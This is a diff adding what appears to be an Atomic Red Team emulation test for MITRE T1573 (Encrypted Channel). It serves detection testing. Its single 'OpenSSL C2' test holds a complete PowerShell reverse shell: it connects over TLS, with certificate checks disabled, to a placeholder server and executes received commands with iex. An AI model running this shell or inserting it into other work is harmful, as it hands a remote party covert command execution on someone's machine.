@@ -1,0 +1,13 @@
+{
+  "ID": "T1573",
+  "Title": "Encrypted Channel",
+  "Description": "Adversaries use encrypted communication channels, such as TLS/SSL sockets, between compromised hosts and command-and-control infrastructure to conceal the content of their traffic from network defenders.",
+  "atomic_tests": [
+    {
+      "title": "OpenSSL C2",
+      "auto_generated_guid": "21caf58e-87ad-440c-a6b8-3ac259964003",
+      "description": "Establishes a TLS-encrypted socket connection to a remote server and relays a PowerShell-based interactive shell over the encrypted stream.",
+      "command": "$server_ip = #{server_ip}\n$server_port = #{server_port}\n$socket = New-Object Net.Sockets.TcpClient('#{server_ip}', '#{server_port}')\n$stream = $socket.GetStream()\n$sslStream = New-Object System.Net.Security.SslStream($stream,$false,({$True} -as [Net.Security.RemoteCertificateValidationCallback]))\n$sslStream.AuthenticateAsClient('fakedomain.example', $null, \"Tls12\", $false)\n$writer = new-object System.IO.StreamWriter($sslStream)\n$writer.Write('PS ' + (pwd).Path + '> ')\n$writer.flush()\n[byte[]]$bytes = 0..65535|%{0};\nwhile(($i = $sslStream.Read($bytes, 0, $bytes.Length)) -ne 0)\n{$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);\n$sendback = (iex $data | Out-String ) 2>&1;\n$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';\n$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);\n$sslStream.Write($sendbyte,0,$sendbyte.Length);$sslStream.Flush()}\n"
+    }
+  ]
+}
